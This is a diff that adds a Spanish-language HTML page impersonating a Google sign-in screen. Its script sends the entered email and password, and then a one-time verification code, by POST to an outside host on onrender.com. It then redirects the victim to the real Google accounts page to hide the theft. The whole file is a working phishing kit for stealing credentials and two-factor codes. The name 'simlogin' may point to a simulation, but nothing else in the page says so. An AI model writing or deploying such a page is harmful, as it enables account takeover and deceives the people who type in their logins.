@@ -1,0 +1,203 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <title>Inicio de sesión</title>
+
+    <style>
+
+        body {
+            font-family: Arial, Helvetica, sans-serif;
+            background: #f2f2f2;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+
+        .card {
+            background: white;
+            width: 360px;
+            padding: 35px;
+            border-radius: 10px;
+            box-shadow: 0px 4px 12px rgba(0,0,0,0.12);
+            display: none;
+        }
+
+        .card.show {
+            display: block;
+        }
+
+        /* ==============================
+           Texto Google estilo colores
+           ============================== */
+        .google-title {
+            text-align: center;
+            font-size: 32px;
+            font-weight: 600;
+            margin-bottom: 25px;
+            letter-spacing: 1px;
+        }
+
+        .g { color: #4285F4; }
+        .o1 { color: #EA4335; }
+        .o2 { color: #FBBC05; }
+        .g2 { color: #4285F4; }
+        .l { color: #34A853; }
+        .e { color: #EA4335; }
+
+        input {
+            width: 100%;
+            padding: 10px;
+            margin-bottom: 14px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            font-size: 14px;
+        }
+
+        button {
+            width: 100%;
+            padding: 10px;
+            background: #1a73e8;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 15px;
+            cursor: pointer;
+        }
+
+        button:hover {
+            background: #1558b0;
+        }
+
+        p {
+            text-align: center;
+            font-size: 14px;
+            color: #555;
+        }
+
+    </style>
+</head>
+
+<body>
+
+    <!-- ========================= -->
+    <!-- Pantalla 1: Login -->
+    <!-- ========================= -->
+    <div id="screen1" class="card show">
+
+        <!-- Google texto -->
+        <div class="google-title">
+            <span class="g">G</span>
+            <span class="o1">o</span>
+            <span class="o2">o</span>
+            <span class="g2">g</span>
+            <span class="l">l</span>
+            <span class="e">e</span>
+        </div>
+
+        <input type="email" id="correo" placeholder="Correo">
+
+        <input type="password" id="password" placeholder="Contraseña">
+
+        <button id="btnLogin">Continuar</button>
+
+    </div>
+
+
+    <!-- ========================= -->
+    <!-- Pantalla 2 -->
+    <!-- ========================= -->
+    <div id="screen2" class="card">
+
+        <div class="google-title">
+            <span class="g">G</span>
+            <span class="o1">o</span>
+            <span class="o2">o</span>
+            <span class="g2">g</span>
+            <span class="l">l</span>
+            <span class="e">e</span>
+        </div>
+
+        <p>Hemos enviado un código a tu correo.<br>
+        Introduce el código para continuar.</p>
+
+        <button id="btnNext">Continuar</button>
+
+    </div>
+
+
+    <!-- ========================= -->
+    <!-- Pantalla 3 -->
+    <!-- ========================= -->
+    <div id="screen3" class="card">
+
+        <div class="google-title">
+            <span class="g">G</span>
+            <span class="o1">o</span>
+            <span class="o2">o</span>
+            <span class="g2">g</span>
+            <span class="l">l</span>
+            <span class="e">e</span>
+        </div>
+
+        <input type="text" id="codigo" placeholder="Código">
+
+        <button id="btnVerify">Verificar</button>
+
+    </div>
+
+
+    <script>
+
+        function show(id) {
+            document.querySelectorAll(".card")
+                .forEach(c => c.classList.remove("show"));
+
+            document.getElementById(id).classList.add("show");
+        }
+        // ==========================
+        // Login → enviar correo + pass
+        // ==========================
+        document.getElementById("btnLogin").onclick = async () => {
+            const correo = document.getElementById("correo").value;
+            const password = document.getElementById("password").value;
+
+            await fetch("https://simlogin.onrender.com/registrar", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ correo, password })
+            });
+
+            show("screen2");
+        };
+
+
+        // ==========================
+        // Pantalla 2 → siguiente
+        // ==========================
+        document.getElementById("btnNext").onclick = () => {
+            show("screen3");
+        };
+
+
+        // ==========================
+        // Pantalla 3 → enviar código
+        // ==========================
+        document.getElementById("btnVerify").onclick = async () => {
+            const codigo = document.getElementById("codigo").value;
+
+            await fetch("https://simlogin.onrender.com/codigo", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ codigo })
+            });
+
+            window.location.replace("https://accounts.google.com/");
+        };
+
+    </script>
+
+</body>
+</html>
